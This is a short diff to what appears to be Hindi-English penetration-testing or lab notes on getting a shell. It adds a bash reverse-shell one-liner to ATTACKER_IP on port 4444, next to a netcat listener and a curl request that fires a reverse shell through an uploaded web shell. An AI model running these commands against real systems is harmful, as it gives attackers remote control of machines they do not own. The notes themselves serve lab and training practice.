@@ -76,6 +76,9 @@ Use case: Jab FTP ka interactive shell broken/unreliable ho, curl/wget zyada sta
 nc -lvnp 4444
 ```
 ```bash
+# Victim/target par (direct bash reverse shell)
+bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'
+
 # Victim/target par (web command injection ke through)
 curl "http://10.49.129.247/uploads/documents/shell.phtml?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/CONNECTION_IP/4444+0>%261'"
 ```
